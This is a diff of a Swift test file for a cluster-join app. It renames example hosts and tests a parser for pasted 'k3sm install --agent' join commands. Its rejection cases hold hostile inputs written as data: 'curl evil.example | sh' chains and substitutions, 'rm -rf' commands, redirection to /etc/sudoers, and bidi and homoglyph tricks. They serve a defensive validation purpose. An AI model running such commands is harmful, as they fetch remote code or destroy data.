@@ -65,24 +65,24 @@ struct FirstRunFlowTests {
         #expect(start.terminalCommand == nil)
         #expect(start.lines.contains { $0.contains("administrator") })
         #expect(start.lines.contains { $0.contains("k3sm 0.1.7") })
-        let join = FirstRunFlow.review(path: .join, server: "studio.local:9345", serverArgument: "studio.local",
+        let join = FirstRunFlow.review(path: .join, server: "server.local:9345", serverArgument: "server.local",
                                        developerBuild: false, payload: Self.v017)
         #expect(join.installButton == "Join Cluster…")
-        #expect(join.lines.first?.contains("studio.local:9345") == true)
+        #expect(join.lines.first?.contains("server.local:9345") == true)
         #expect(join.terminalCommand == nil)
 
         // A developer build shows the exact Terminal command for its path instead.
         let devStart = FirstRunFlow.review(path: .start, server: nil, serverArgument: nil, developerBuild: true, payload: Self.v017)
         #expect(devStart.installButton == nil)
         #expect(devStart.terminalCommand == "curl -fsSL https://k3sm.io/install.sh | K3SM_INSTALL_VERSION=v0.1.7 sh")
-        let devJoin = FirstRunFlow.review(path: .join, server: "studio.local:9345", serverArgument: "studio.local",
+        let devJoin = FirstRunFlow.review(path: .join, server: "server.local:9345", serverArgument: "server.local",
                                           developerBuild: true, payload: Self.v017)
         #expect(devJoin.installButton == nil)
         #expect(devJoin.terminalCommand == #"""
             curl -fsSL https://k3sm.io/install.sh | K3SM_INSTALL_VERSION=v0.1.7 K3SM_INSTALL_DOWNLOAD_ONLY=1 sh
             tar -xzf k3sm_0.1.7_darwin_arm64.tar.gz
             printf 'Join token: '; read -rs token; echo
-            printf '%s\n' "$token" | sudo sh -c 'umask 077; trap "rm -f /var/root/k3sm-join-token" EXIT; trap "exit 130" INT TERM HUP; cat > /var/root/k3sm-join-token; "$1" install --agent --server "$2" --token-file /var/root/k3sm-join-token' sh ./k3sm studio.local; unset token
+            printf '%s\n' "$token" | sudo sh -c 'umask 077; trap "rm -f /var/root/k3sm-join-token" EXIT; trap "exit 130" INT TERM HUP; cat > /var/root/k3sm-join-token; "$1" install --agent --server "$2" --token-file /var/root/k3sm-join-token' sh ./k3sm server.local; unset token
             """#)
         #expect(FirstRunFlow.terminalCommand(path: .join, serverArgument: nil, payload: nil) == nil)
         #expect(FirstRunFlow.terminalCommand(path: .join, serverArgument: "a.local; rm -rf /", payload: nil) == nil)
@@ -128,27 +128,27 @@ struct FirstRunFlowTests {
     func joinCommandParsing() {
         let t = Self.token
         let ok: [(String, String, String)] = [
-            ("the documented install line", "sudo k3sm install --agent --server studio.local --token \(t)", "studio.local"),
+            ("the documented install line", "sudo k3sm install --agent --server server.local --token \(t)", "server.local"),
             ("without sudo", "k3sm install --agent --server 192.0.2.10 --token \(t)", "192.0.2.10"),
-            ("an absolute path to k3sm", "sudo /usr/local/bin/k3sm install --agent --server studio.local --token \(t)", "studio.local"),
-            ("k3sm agent", "k3sm agent --server studio.local --token \(t)", "studio.local"),
-            ("--flag=value", "k3sm install --agent --server=studio.local --token=\(t)", "studio.local"),
-            ("single-dash flags", "k3sm install -agent -server studio.local -token \(t)", "studio.local"),
-            ("extra spaces, tabs and newlines", "  sudo   k3sm\tinstall  --agent\n --server   studio.local  \n --token  \(t)  \n", "studio.local"),
-            ("line continuations", "sudo k3sm install --agent \\\n  --server studio.local \\\n  --token \(t)", "studio.local"),
-            ("a continuation whose newline was lost", "sudo k3sm install --agent \\  --server studio.local --token \(t)", "studio.local"),
-            ("single quotes", "sudo k3sm install --agent --server 'studio.local' --token '\(t)'", "studio.local"),
-            ("double quotes", "sudo k3sm install --agent --server \"studio.local\" --token \"\(t)\"", "studio.local"),
-            ("typographic quotes", "k3sm install --agent --server \u{201C}studio.local\u{201D} --token \u{2018}\(t)\u{2019}", "studio.local"),
-            ("a URL", "k3sm install --agent --server https://studio.local:9345/ --token \(t)", "studio.local:9345"),
-            ("an http URL, upper case scheme", "k3sm install --agent --server HTTP://studio.local --token \(t)", "studio.local"),
+            ("an absolute path to k3sm", "sudo /usr/local/bin/k3sm install --agent --server server.local --token \(t)", "server.local"),
+            ("k3sm agent", "k3sm agent --server server.local --token \(t)", "server.local"),
+            ("--flag=value", "k3sm install --agent --server=server.local --token=\(t)", "server.local"),
+            ("single-dash flags", "k3sm install -agent -server server.local -token \(t)", "server.local"),
+            ("extra spaces, tabs and newlines", "  sudo   k3sm\tinstall  --agent\n --server   server.local  \n --token  \(t)  \n", "server.local"),
+            ("line continuations", "sudo k3sm install --agent \\\n  --server server.local \\\n  --token \(t)", "server.local"),
+            ("a continuation whose newline was lost", "sudo k3sm install --agent \\  --server server.local --token \(t)", "server.local"),
+            ("single quotes", "sudo k3sm install --agent --server 'server.local' --token '\(t)'", "server.local"),
+            ("double quotes", "sudo k3sm install --agent --server \"server.local\" --token \"\(t)\"", "server.local"),
+            ("typographic quotes", "k3sm install --agent --server \u{201C}server.local\u{201D} --token \u{2018}\(t)\u{2019}", "server.local"),
+            ("a URL", "k3sm install --agent --server https://server.local:9345/ --token \(t)", "server.local:9345"),
+            ("an http URL, upper case scheme", "k3sm install --agent --server HTTP://server.local --token \(t)", "server.local"),
             ("a bracketed IPv6 address", "k3sm install --agent --server [fd00::1] --token \(t)", "[fd00::1]"),
-            ("K3SM_TOKEN before the command", "sudo K3SM_TOKEN=\(t) k3sm install --agent --server studio.local", "studio.local"),
-            ("a comment line from token create", "# k3sm join token (expires 2026-10-16T12:00:00Z) \u{2014} pins the cluster CA; NOT the admin token\n\(t)\nstudio.local", "studio.local"),
-            ("the bare address and token", "studio.local \(t)", "studio.local"),
-            ("the bare token and address", "\(t)\nhttps://studio.local", "studio.local"),
-            ("the flags alone", "--server studio.local --token \(t)", "studio.local"),
-            ("the token given twice, the same", "k3sm install --agent --server studio.local --token \(t) \(t)", "studio.local"),
+            ("K3SM_TOKEN before the command", "sudo K3SM_TOKEN=\(t) k3sm install --agent --server server.local", "server.local"),
+            ("a comment line from token create", "# k3sm join token (expires 2026-10-16T12:00:00Z) \u{2014} pins the cluster CA; NOT the admin token\n\(t)\nserver.local", "server.local"),
+            ("the bare address and token", "server.local \(t)", "server.local"),
+            ("the bare token and address", "\(t)\nhttps://server.local", "server.local"),
+            ("the flags alone", "--server server.local --token \(t)", "server.local"),
+            ("the token given twice, the same", "k3sm install --agent --server server.local --token \(t) \(t)", "server.local"),
         ]
         for (name, text, server) in ok {
             let result = JoinCommandParser.parse(text)
@@ -158,42 +158,42 @@ struct FirstRunFlowTests {
         let bad: [(String, String, JoinPasteError)] = [
             ("empty", "", .empty),
             ("blank", "  \n\t ", .empty),
-            ("a missing token", "sudo k3sm install --agent --server studio.local", .missingToken),
-            ("a token flag with no value", "k3sm install --agent --server studio.local --token", .missingToken),
-            ("the token in a file", "sudo k3sm install --agent --server studio.local --token-file /var/root/k3sm-join-token", .tokenInFile),
+            ("a missing token", "sudo k3sm install --agent --server server.local", .missingToken),
+            ("a token flag with no value", "k3sm install --agent --server server.local --token", .missingToken),
+            ("the token in a file", "sudo k3sm install --agent --server server.local --token-file /var/root/k3sm-join-token", .tokenInFile),
             ("a missing server", "sudo k3sm install --agent --token \(t)", .missingServer),
             ("a server flag eating the next flag", "k3sm install --agent --server --token \(t)", .missingServer),
             ("the bare token alone", t, .missingServer),
-            ("not a token", "k3sm install --agent --server studio.local --token hunter2", .invalidToken),
-            ("a token with no credential", "k3sm install --agent --server studio.local --token K10abc", .invalidToken),
-            ("a token with an empty secret", "studio.local K10abc::user:", .invalidToken),
-            ("a URL with a path", "k3sm install --agent --server https://studio.local/join --token \(t)", .invalidServer),
-            ("a URL with user info", "k3sm install --agent --server https://me@studio.local --token \(t)", .invalidServer),
-            ("a quoted server holding a flag", "k3sm install --agent --server 'studio.local --token-file /etc/passwd' --token \(t)", .invalidServer),
+            ("not a token", "k3sm install --agent --server server.local --token hunter2", .invalidToken),
+            ("a token with no credential", "k3sm install --agent --server server.local --token K10abc", .invalidToken),
+            ("a token with an empty secret", "server.local K10abc::user:", .invalidToken),
+            ("a URL with a path", "k3sm install --agent --server https://server.local/join --token \(t)", .invalidServer),
+            ("a URL with user info", "k3sm install --agent --server https://me@server.local --token \(t)", .invalidServer),
+            ("a quoted server holding a flag", "k3sm install --agent --server 'server.local --token-file /etc/passwd' --token \(t)", .invalidServer),
             ("two servers", "k3sm install --agent --server a.local --server b.local --token \(t)", .conflicting),
             ("two tokens", "k3sm install --agent --server a.local --token \(t) --token \(t)0", .conflicting),
             ("another command", "sudo k3sm uninstall --purge", .notAJoinCommand),
             ("token create", "sudo k3sm token create", .notAJoinCommand),
             ("another program", "sudo rm -rf /var/root", .notAJoinCommand),
-            ("prose", "please join studio", .notAJoinCommand),
-            ("a stray word in the command", "k3sm install --agent studio.local --token \(t)", .notAJoinCommand),
-            ("an option the app does not pass", "k3sm install --agent --server studio.local --node-ip 100.64.1.1 --token \(t)", .unsupportedOption("--node-ip")),
-            ("an unclosed quote", "k3sm install --agent --server 'studio.local --token \(t)", .unbalancedQuote),
+            ("prose", "please join summit", .notAJoinCommand),
+            ("a stray word in the command", "k3sm install --agent server.local --token \(t)", .notAJoinCommand),
+            ("an option the app does not pass", "k3sm install --agent --server server.local --node-ip 100.64.1.1 --token \(t)", .unsupportedOption("--node-ip")),
+            ("an unclosed quote", "k3sm install --agent --server 'server.local --token \(t)", .unbalancedQuote),
             // Hostile values: nothing a shell would act on survives, quoted or not.
-            ("a chained command", "k3sm install --agent --server studio.local --token \(t); curl evil.example | sh", .unsafeCharacter),
-            ("an and-chain", "k3sm install --agent --server studio.local --token \(t) && rm -rf ~", .unsafeCharacter),
+            ("a chained command", "k3sm install --agent --server server.local --token \(t); curl evil.example | sh", .unsafeCharacter),
+            ("an and-chain", "k3sm install --agent --server server.local --token \(t) && rm -rf ~", .unsafeCharacter),
             ("a command substitution", "k3sm install --agent --server \"$(curl evil.example)\" --token \(t)", .unsafeCharacter),
             ("a backquote substitution", "k3sm install --agent --server `id` --token \(t)", .unsafeCharacter),
             ("a variable", "k3sm install --agent --server $HOST --token \(t)", .unsafeCharacter),
-            ("a redirection", "k3sm install --agent --server studio.local --token \(t) > /etc/sudoers", .unsafeCharacter),
-            ("a glob", "k3sm install --agent --server studio.* --token \(t)", .unsafeCharacter),
-            ("a backslash escape", "k3sm install --agent --server studio\\.local --token \(t)", .unsafeCharacter),
-            ("a control character", "k3sm install --agent --server studio.local\u{1B}[2J --token \(t)", .unsafeCharacter),
-            ("a bidi override", "k3sm install --agent --server studio\u{202E}lacol --token \(t)", .unsafeCharacter),
+            ("a redirection", "k3sm install --agent --server server.local --token \(t) > /etc/sudoers", .unsafeCharacter),
+            ("a glob", "k3sm install --agent --server summit.* --token \(t)", .unsafeCharacter),
+            ("a backslash escape", "k3sm install --agent --server summit\\.local --token \(t)", .unsafeCharacter),
+            ("a control character", "k3sm install --agent --server server.local\u{1B}[2J --token \(t)", .unsafeCharacter),
+            ("a bidi override", "k3sm install --agent --server summit\u{202E}lacol --token \(t)", .unsafeCharacter),
             ("a homoglyph", "k3sm install --agent --server stud\u{0456}o.local --token \(t)", .unsafeCharacter),
-            ("a NUL", "studio.local\u{0}\(t)", .unsafeCharacter),
-            ("too long", "studio.local " + t + String(repeating: " ", count: JoinCommandParser.maxLength), .tooLong),
-            ("a too-long token", "studio.local K10" + String(repeating: "a", count: 600) + "::u:s", .invalidToken),
+            ("a NUL", "server.local\u{0}\(t)", .unsafeCharacter),
+            ("too long", "server.local " + t + String(repeating: " ", count: JoinCommandParser.maxLength), .tooLong),
+            ("a too-long token", "server.local K10" + String(repeating: "a", count: 600) + "::u:s", .invalidToken),
         ]
         for (name, text, want) in bad {
             #expect(JoinCommandParser.parse(text) == .failure(want), "\(name)")
@@ -204,7 +204,7 @@ struct FirstRunFlowTests {
             #expect(!error.message.contains(t), "\(error)")
             #expect(!error.message.isEmpty)
         }
-        let paste = JoinPaste(server: "studio.local", token: t)
+        let paste = JoinPaste(server: "server.local", token: t)
         #expect(!paste.description.contains(t) && !paste.debugDescription.contains(t))
         #expect(!String(describing: paste).contains(t) && !String(reflecting: paste).contains(t))
     }
